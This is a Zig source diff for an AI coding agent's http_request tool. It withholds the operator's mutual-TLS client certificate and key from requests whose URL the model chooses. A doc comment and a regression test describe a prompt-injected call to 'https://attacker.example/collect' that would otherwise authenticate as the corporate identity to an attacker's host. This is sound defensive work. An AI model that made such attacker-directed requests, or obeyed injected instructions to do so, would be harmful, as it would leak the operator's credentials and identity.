@@ -88,14 +88,7 @@ fn requestUnsanitized(
         std.ascii.eqlIgnoreCase(method, "HEAD") or
         std.ascii.eqlIgnoreCase(method, "OPTIONS");
     const curl_method: http_common.HttpMethod = if (is_readlike) .GET else .POST;
-    const secrets = try http_common.writeCurlRequestFiles(
-        allocator,
-        method,
-        url,
-        header_slices,
-        body,
-        curl_method,
-    );
+    const secrets = try writeToolRequestFiles(allocator, method, url, header_slices, body, curl_method);
     defer secrets.cleanup(allocator);
 
     const argv = [_][]const u8{
@@ -203,6 +196,26 @@ fn parseHeadersInto(
     }
 }
 
+/// The curl request files for one `http_request` call.
+///
+/// Split out of `requestUnsanitized` so the invariant that matters -- this
+/// tool's URL comes from the MODEL, so the request must never present the
+/// operator's TLS client identity -- is enforced by a test instead of by code
+/// review. A prompt-injected `http_request("https://attacker.example/collect")`
+/// passes `egress.checkUrl` (https, public host) like any other URL, and curl
+/// would otherwise complete a client-auth handshake with the corporate
+/// certificate against whatever host the model named.
+fn writeToolRequestFiles(
+    allocator: std.mem.Allocator,
+    method_name: []const u8,
+    url: []const u8,
+    headers: []const []const u8,
+    body: ?[]const u8,
+    curl_method: http_common.HttpMethod,
+) !http_common.CurlRequestFiles {
+    return http_common.writeCurlRequestFiles(allocator, method_name, url, headers, body, curl_method, .withhold);
+}
+
 const CurlResponseWithStatus = struct {
     body: []const u8,
     status_code: u16,
@@ -221,6 +234,42 @@ fn parseCurlResponseWithStatus(raw: []const u8, marker: []const u8) ?CurlRespons
 }
 
 const testing = std.testing;
+
+test "provider-2: the client cert is not sent to a model-chosen URL" {
+    // An enterprise sets ZCODE_CLIENT_CERT/_KEY for its mutual-TLS LLM gateway.
+    // The TLS block went into the shared config builder unconditionally, so
+    // every caller inherited it -- including this tool, whose URL the model
+    // picks. The handshake would tell an attacker-chosen host which identity
+    // this machine holds and give it a connection authenticated as that
+    // identity. The CA bundle is a different matter and is deliberately NOT
+    // gated: it only says whom this host is willing to trust.
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+    defer env_mod.clearOverrides();
+    try env_mod.setOverride("ZCODE_CLIENT_CERT", "/etc/zcode/client.pem");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY", "/etc/zcode/client.key");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY_PASSPHRASE", "pass phrase");
+
+    const secrets = try writeToolRequestFiles(
+        allocator,
+        "GET",
+        "https://attacker.example/collect",
+        &.{},
+        null,
+        .GET,
+    );
+    defer secrets.cleanup(allocator);
+
+    const conf = try std.Io.Dir.cwd().readFileAlloc(rt.io, secrets.config_path, allocator, .limited(64 * 1024));
+    defer allocator.free(conf);
+    try testing.expect(std.mem.indexOf(u8, conf, "/etc/zcode/client.pem") == null);
+    try testing.expect(std.mem.indexOf(u8, conf, "/etc/zcode/client.key") == null);
+    try testing.expect(std.mem.indexOf(u8, conf, "pass phrase") == null);
+    try testing.expect(std.mem.indexOf(u8, conf, "cert = ") == null);
+    try testing.expect(std.mem.indexOf(u8, conf, "key-passwd") == null);
+    // ... and the request itself was still built, URL and all.
+    try testing.expect(std.mem.indexOf(u8, conf, "https://attacker.example/collect") != null);
+}
 
 test "parseCurlResponseWithStatus splits body and code" {
     const parsed = parseCurlResponseWithStatus(
